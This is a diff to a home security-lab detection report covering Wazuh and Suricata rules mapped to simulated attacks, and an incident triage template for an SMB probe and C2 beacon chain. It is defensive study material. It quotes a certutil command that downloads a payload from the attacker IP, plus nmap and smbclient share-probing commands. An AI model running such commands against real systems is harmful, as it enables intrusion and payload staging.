@@ -68,7 +68,7 @@ flowchart LR
 | **10** | Registry Run-Key Persistence | `win10` (local) | `T1547.001` | `92302` (**6**), `92041` (**10**), `100106` (**12**) | — | Sysmon EID `13` | Detected |
 | **11a** | HTTP C2 Beacon (`GET /beacon`) | `win10` → `kali:80` | `T1071.001` | `rule: null` *(gap)* | **`86601`** / `sid:1000002` (**3**) | Sysmon `3` + Suricata | **Closed (NIDS)** |
 | **11b** | Ingress Transfer (`certutil.exe`) | `win10` ← `kali:80` | `T1105` | `100109` (**12**) | — | Win Event `4688` | Detected |
-| **12** | SMB Scan & Share Enumeration | `kali` → `win10:445` | `T1021.002`, `T1135` | `100110` (**10**) | **`86601`** / `sid:1000001` (**3**) | Event `4625` + Suricata | **Host + NIDS** |
+| **12** | Attempted SMB Access & Recon (`445/tcp`) | `kali` → `win10:445` | `T1021.002` *(attempted)*, `T1135` | `100110` (**10**) | **`86601`** / `sid:1000001` (**3**) | Event `4625` + Suricata | **Host + NIDS** |
 
 > Custom rules reference: [`setup-and-lab-architecture/local_rules.xml`](../setup-and-lab-architecture/local_rules.xml) and [`setup-and-lab-architecture/suricata-local.rules`](../setup-and-lab-architecture/suricata-local.rules).
 
@@ -97,15 +97,18 @@ Suricata `v8.0.9` runs in `AF_PACKET` IDS mode on `kali-attacker` (`HOME_NET: "[
 
 ---
 
-## 4. Incident Investigation Walkthrough (Tier 1 → Tier 2)
+## 4. Incident Investigation Walkthrough & Analyst Template
 
-A chronological triage of the correlated Attack 12 / Attack 11 chain inside Wazuh:
+Standardized Tier 1/2 triage flow applied to the correlated **Attack 12 / Attack 11** chain inside Wazuh:
 
-1. **Initial Alert (Network Layer — Tier 1):** At `21:24:58`, Wazuh Rule `86601` (`sid:1000001`) fires on `kali-attacker` showing TCP SYN activity from `192.168.100.204` to `192.168.100.81:445` (SMB recon).
-2. **Host Pivot (Lateral Movement):** Filtering `win10-victim` events for source `192.168.100.204` surfaces Rule `100110` (Level `10`, Event `4625` Type `3`) — failed SMB logon attempts against `bercht`, `Administrator`, and `backdoor` — confirming active credential probing rather than benign scanning.
-3. **Second Network Alert (C2 Beacon):** At `21:26:36`, Rule `86601` (`sid:1000002`) flags outbound HTTP `GET /beacon` from `192.168.100.81` → `192.168.100.204:80`.
-4. **Host Pivot (Ingress Transfer — Tier 2):** Querying `win10-victim` Event `4688` rules reveals Rule `100109` (Level `12`, `T1105`) capturing `certutil.exe -urlcache -split -f http://192.168.100.204/payload.txt C:\Windows\Temp\payload.txt`.
-5. **Verdict & Containment:** **True Positive — Unauthorized internal recon + LOLBin payload staging.** Recommended immediate actions: isolate `192.168.100.81` from `192.168.100.0/24`, block `192.168.100.204` on host/perimeter firewalls, remove `C:\Windows\Temp\payload.txt` and clear `certutil` cache, inspect for persistence (`schtasks`, `HKCU\...\Run`, rogue accounts), and reset targeted credentials.
+| Stage | Template Prompt | Case Application (`2026-12-25`, `192.168.100.204` ↔ `192.168.100.81`) |
+| :--- | :--- | :--- |
+| **1. Alert** | Triggering rule ID, timestamp, sensor/agent, src → dst | `21:24:58` — Rule `86601` (`sid:1000001`, Level `3`) on `kali-attacker`: TCP SYN `192.168.100.204 → 192.168.100.81:445`. Followed at `21:26:36` by `sid:1000002`: HTTP `GET /beacon` `192.168.100.81 → 192.168.100.204:80`. |
+| **2. Initial Triage** | Confirm asset roles, check if traffic is authorized, scope time window (±15 min) | Confirmed `192.168.100.81` (`win10-victim`) is a workstation and `192.168.100.204` is an unauthorized peer (no approved scan/change ticket). Pivoted to host logs for both IPs. |
+| **3. Evidence Examined** | Network (`eve.json`), Windows Security (`4625`, `4688`), Sysmon (`3`, `13`), FIM | • Suricata `eve.json` / `alerts.json` (`sid:1000001`, `1000002`)<br/>• `win10-victim` Event `4625` Logon Type `3` (Rule `100110`): failed SMB auth for `bercht`, `Administrator`, `backdoor` from `192.168.100.204`; anonymous `smbclient -N` returned `NT_STATUS_ACCESS_DENIED`<br/>• `win10-victim` Event `4688` (Rule `100109`): `certutil.exe -urlcache -split -f http://192.168.100.204/payload.txt C:\Windows\Temp\payload.txt` |
+| **4. Findings** | Confirmed behavior vs. unconfirmed/failed attempts | **True Positive — Failed SMB probing + confirmed HTTP beacon & LOLBin staging.** Note: SMB evidence shows **scan and failed auth only** (`4625`); *no* successful SMB logon or lateral movement occurred. Separate host telemetry confirmed outbound `GET /beacon` (`404`) and `certutil.exe` download attempt. |
+| **5. Severity** | Final incident severity & justification | **High / Critical (Escalated to Level `12`)** — network alerts alone are Level `3`, failed SMB auth is Level `10` (`100110`), and confirmed LOLBin ingress (`100109`, `T1105`) escalates overall handling to Critical. |
+| **6. Recommended Response** | Containment, eradication, recovery, detection tuning | 1. Isolate `192.168.100.81` and block `192.168.100.204` on host/perimeter firewalls.<br/>2. Delete `C:\Windows\Temp\payload.txt` and clear `certutil` cache.<br/>3. Hunt for persistence (`schtasks`, `HKCU\...\Run`, rogue local accounts) and reset targeted credentials (`bercht`, `Administrator`).<br/>4. Promote high-confidence Suricata SIDs to Level `10`–`12` child rules and add `4625` burst aggregation. |
 
 ---
 
@@ -190,8 +193,9 @@ One primary proof screenshot per attack; additional captures live in [`screensho
 
 ![Attack 11b — Rule 100109 certutil download](../screenshots/attack11-dashboard-rule-100109.png)
 
-### Attack 12 — SMB Lateral Movement (`T1021.002`, `T1135`) · Rule `100110` (Level `10`) + Suricata `sid:1000001`
+### Attack 12 — Attempted SMB Access & Recon (`T1021.002` *attempted*, `T1135`) · Rule `100110` (Level `10`) + Suricata `sid:1000001`
 - [`12_smb_lateral_movement.sh`](../attacks/12_smb_lateral_movement.sh): `nmap -p 445 --script smb-enum-shares 192.168.100.81` + `smbclient` auth tests against `ADMIN$` and `C$`.
+- **Evidence Scope:** Captured TCP/445 SYN scan (`sid:1000001`) and **failed** SMB authentication (`Event 4625`, Logon Type `3`, Rule `100110`; anonymous `-N` returned `NT_STATUS_ACCESS_DENIED`). **No successful lateral movement or share access occurred.**
 - More: [100110 terminal](../screenshots/attack12-terminal-rule-100110.png)
 
 ![Attack 12 — Rule 100110 SMB failed network logons](../screenshots/attack12-dashboard-rule-100110.png)
